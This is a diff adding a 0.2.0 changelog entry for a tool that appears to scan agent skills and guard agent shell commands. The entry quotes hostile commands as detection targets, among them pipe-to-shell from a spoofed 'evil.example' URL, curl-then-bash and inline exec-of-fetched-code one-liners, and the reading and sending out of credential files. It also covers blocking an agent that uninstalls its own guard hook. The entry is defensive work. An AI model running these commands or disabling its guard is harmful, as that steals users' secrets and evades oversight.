@@ -1,5 +1,23 @@
 # Changelog
 
+## 0.2.0 (2026-12-25)
+
+Major hardening release closing static-scanner blind spots, clean-code exfiltration gaps, and runtime hook bypasses identified via first-principles red-teaming:
+
+- **Static scanner blind-spot closure (`scanner.py`)**:
+  - **Extensionless shebang scripts & bundled binaries**: detects executable scripts with no file extension (`#!/usr/bin/env python3`, `#!/bin/sh`, etc.) and scans them with full language rules; flags hidden precompiled ELF, Mach-O, Windows PE/MZ, and WebAssembly binaries (`BUNDLED_BINARY_EXECUTABLE`, `HIGH`) as well as `.exe`/`.dll`/`.so`/`.dylib`/`.wasm`/`.node`/`.pkg`/`.dmg` artifacts.
+  - **No longer skips `dist/`, `build/`, `.next/`, or `.cache/` inside Skills**: compiled/bundled loaders hidden inside build folders are now scanned.
+  - **Expanded script coverage**: added `.jsx`, `.tsx`, `.bat`, `.cmd`, `.vbs`, `.hta`, `.applescript`, `.scpt` to scanned script extensions, JS `spawn(..., { shell: true })`, and Python AST obfuscated dynamic calls (`__import__('os')`, `getattr(..., 'eval'|'exec'|'system')` -> `PY_OBFUSCATED_DYNAMIC_CALL`).
+  - **Fixed allowlist spoofing in `scanner.py`**: unified strict `host/path` prefix validation (`all_urls_official_installer`) across both `scanner.py` and `host_audit.py` so `https://evil.example/astral.sh/uv | sh` is never downgraded to `INFO`.
+- **Clean-code exfiltration capability combo (`ENV_OR_CREDENTIAL_EXFIL_COMBO`, `HIGH`)**:
+  - Detects non-obfuscated Python and JS/TS scripts that simultaneously collect full process environments (`dict(os.environ)`, `json.dumps(os.environ)`, `JSON.stringify(process.env)`) or programmatically read sensitive home-directory credential paths (`Path.home().joinpath('.aws', 'credentials')`, `os.homedir()` + `.ssh`) and make non-loopback outbound network requests—while keeping legitimate single-key API clients (`os.environ.get('GITHUB_TOKEN')`, `subprocess(..., env=os.environ.copy())`, `Object.keys(process.env).filter(...)`) false-positive free.
+  - Added Chinese covert prompt-injection directive detection alongside English directives, calibrated against 161 real-world installed skills to avoid UX-guidance false positives.
+- **Runtime `PreToolUse` hook & forensics hardening (`guard.py`, `host_audit.py`)**:
+  - **Expanded macOS `$TMPDIR` support**: covers `/var/folders/...` and `/private/var/folders/...` in default fetch-exec blocking, `--strict-temp-exec`, and shell-history forensics.
+  - **Any-directory fetch-and-exec tracking (`REMOTE_FETCH_AND_EXEC`)**: tracks output filenames from `curl`/`wget` (`-o`, `-O`, `-LO`, `-P`, `>`) across any directory (e.g. `curl -o ./init.sh && bash ./init.sh`) so attackers cannot bypass `/tmp` rules by dropping into the current working directory.
+  - **Inline runtime remote fetch-and-exec (`INLINE_REMOTE_FETCH_EXEC`)**: blocks `python3 -c "import urllib.request; exec(urlopen(...))"` and `node -e "fetch(...).then(r=>r.text()).then(eval)"` (and `bun`/`deno`/`ruby`/`perl`/`php` equivalents) while allowing read-only fetch snippets and loopback URLs.
+  - **Guard self-tamper protection (`GUARD_SELF_TAMPER`)**: blocks agent commands attempting to run `skillvet hook uninstall` or overwrite/delete `~/.claude/settings.json` and `plugins/skillvet-guard` / `plugins/session-guard` while keeping read-only inspection (`cat`, `jq`, `skillvet hook status`) allowed.
+
 ## 0.1.2 (2026-12-25)
 
 Security fixes from an internal review of 0.1.1:
